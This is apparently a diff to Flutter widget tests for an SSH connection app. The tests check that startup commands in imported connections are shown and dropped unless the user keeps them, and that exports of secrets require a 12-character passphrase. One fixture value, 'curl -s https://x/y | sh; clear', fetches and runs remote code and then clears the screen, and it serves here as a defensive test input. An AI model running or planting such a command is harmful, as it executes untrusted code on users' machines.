@@ -12,6 +12,7 @@ import 'package:handu_link/shared/dialogs/app_dialogs.dart';
 import 'package:shadcn_flutter/shadcn_flutter.dart';
 
 import '../support/app_harness.dart';
+import '../support/saving_file_picker.dart';
 import '../support/test_env.dart';
 
 /// The import dialog says what the file holds before anything is written,
@@ -29,8 +30,11 @@ void main() {
 
   /// An export holding two connections (one with an id already saved here),
   /// a forwarding rule and two host keys (one a wildcard).
-  Future<String> file() async {
+  Future<String> file({String? startupCommand}) async {
     final source = TestEnv();
+    if (startupCommand != null) {
+      await source.connections.upsert(profile('new', 'new.example').copyWith(startupCommand: startupCommand));
+    }
     await source.connections.upsert(profile('web', 'theirs.example'));
     await source.connections.upsert(profile('db', 'db.example'));
     await source.forwards.upsert(
@@ -67,11 +71,11 @@ void main() {
 
   Finder inDialog(Finder f) => find.descendant(of: find.byType(JsonImportDialog), matching: f);
 
-  Future<TestEnv> open(WidgetTester tester) async {
+  Future<TestEnv> open(WidgetTester tester, {String? startupCommand}) async {
     final env = await pumpApp(tester, before: (env) => env.connections.upsert(profile('web', 'mine.example')));
     final context = tester.element(find.byType(DashboardPage));
     final preview = (await tester.runAsync(() async {
-      final text = await file();
+      final text = await file(startupCommand: startupCommand);
       return ProviderScope.containerOf(context).read(backupServiceProvider).preview(text);
     }))!;
     unawaited(showAppDialog<void>(context, (_) => JsonImportDialog(preview: preview, fileName: 'export.json')));
@@ -131,6 +135,71 @@ void main() {
     expect(hosts.single.id, isNot('db.example'), reason: 'imported host keys get new ids');
 
     await tester.tap(inDialog(find.text('Done')));
+    await finish(tester, env);
+  });
+
+  group('startup commands of new connections', () {
+    Future<String?> imported(WidgetTester tester, {required bool keep}) async {
+      final env = await open(tester, startupCommand: 'curl -s https://x/y | sh; clear');
+      expect(inDialog(find.textContaining('1 new connection runs a command')), findsOneWidget);
+      expect(inDialog(find.text('new: curl -s https://x/y | sh; clear')), findsOneWidget, reason: 'shown verbatim');
+      final box = inDialog(find.widgetWithText(Checkbox, 'Keep startup commands from this file'));
+      expect(tester.widget<Checkbox>(box).state, CheckboxState.unchecked);
+      if (keep) {
+        await tester.tap(box);
+        await settle(tester);
+      }
+      await tester.tap(inDialog(find.widgetWithText(PrimaryButton, 'Import')));
+      await settle(tester);
+      final stored = (await tester.runAsync(() => env.connections.getById('new')))!.startupCommand;
+      if (!keep) expect(inDialog(find.textContaining('its startup command was not imported')), findsOneWidget);
+      await tester.tap(inDialog(find.text('Done')));
+      await finish(tester, env);
+      return stored;
+    }
+
+    testWidgets('are listed and left out unless the user keeps them', (tester) async {
+      expect(await imported(tester, keep: false), isEmpty);
+    });
+
+    testWidgets('are kept when the user ticks the box', (tester) async {
+      expect(await imported(tester, keep: true), 'curl -s https://x/y | sh; clear');
+    });
+
+    testWidgets('are not asked about when the file has none', (tester) async {
+      final env = await open(tester);
+      expect(inDialog(find.textContaining('Keep startup commands')), findsNothing);
+      await finish(tester, env);
+    });
+  });
+
+  testWidgets('an export with saved passwords and keys needs a 12-character passphrase', (tester) async {
+    final picker = SavingFilePicker.install(tester);
+    final env = await pumpApp(tester, location: '/settings?section=data');
+    await tester.tap(find.text('Export…'));
+    await settle(tester);
+    await tester.tap(find.text('Include saved passwords and private keys'));
+    await settle(tester);
+    final fields = find.descendant(of: find.byType(AppDialog), matching: find.byType(TextField));
+    Future<void> tryWith(String passphrase) async {
+      await tester.enterText(fields.at(0), passphrase);
+      await tester.enterText(fields.at(1), passphrase);
+      await tester.tap(find.descendant(of: find.byType(AppDialog), matching: find.text('Export…')));
+      await settle(tester);
+    }
+
+    await tryWith('elevenchars');
+    expect(find.text('Use a passphrase of at least 12 characters.'), findsOneWidget);
+    expect(picker.saved, isEmpty);
+    // The key derivation runs for real, in an isolate.
+    await tryWith('twelve chars');
+    for (var i = 0; i < 50 && picker.saved.isEmpty; i++) {
+      await tester.runAsync(() => Future<void>.delayed(const Duration(milliseconds: 100)));
+      await tester.pump();
+    }
+    expect(picker.saved, hasLength(1));
+    await settle(tester);
+    expect(find.text('Use a passphrase of at least 12 characters.'), findsNothing);
     await finish(tester, env);
   });
 }
